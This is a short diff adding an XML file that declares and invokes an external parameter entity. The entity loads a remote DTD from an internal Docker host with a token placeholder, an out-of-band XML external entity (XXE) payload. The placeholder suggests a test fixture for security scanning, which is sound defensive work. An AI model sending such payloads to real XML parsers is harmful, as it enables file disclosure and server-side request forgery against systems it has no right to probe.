@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE foo [
+  <!ENTITY % xxe SYSTEM "http://host.docker.internal:8888/xxe-dtd-TOKEN-dtd">
+  %xxe;
+]>
+<foo>test</foo>
